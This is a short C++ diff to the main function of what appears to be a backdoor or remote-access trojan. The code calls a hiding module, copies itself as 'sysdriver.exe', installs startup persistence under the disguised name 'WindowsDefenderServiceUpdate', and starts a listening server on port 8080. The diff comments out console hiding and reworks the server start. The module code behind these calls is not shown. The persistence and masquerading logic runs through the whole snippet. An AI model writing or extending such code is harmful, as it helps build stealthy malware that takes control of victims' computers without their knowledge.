@@ -2,11 +2,13 @@
 #include "modules/hiding.hpp"
 
 int main() {
-    Hiding::HideConsole();
+    // Hiding::HideConsole();
     if (!Hiding::CheckAndMove("SystemUpdate", "sysdriver.exe")) return 0;
     
     Hiding::InstallToStartup("WindowsDefenderServiceUpdate");
-    Server server(8080);
-    server.run();
+    auto server = std::make_shared<Server>(8080);
+    server->start();
+    server->run();
+
     return 0;
 }
